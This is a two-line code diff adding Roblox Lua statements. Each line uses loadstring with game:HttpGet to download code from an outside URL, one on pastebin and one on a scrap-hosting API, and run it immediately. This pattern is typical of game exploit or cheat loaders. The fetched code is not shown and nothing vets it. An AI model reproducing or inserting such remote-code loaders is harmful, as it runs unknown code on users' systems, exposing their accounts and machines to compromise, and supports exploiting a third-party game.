@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/7huKAWhuyOGM1hQL/raw", true))()
+loadstring(game:HttpGet("https://pastebin.com/raw/gT0ugMks"))()
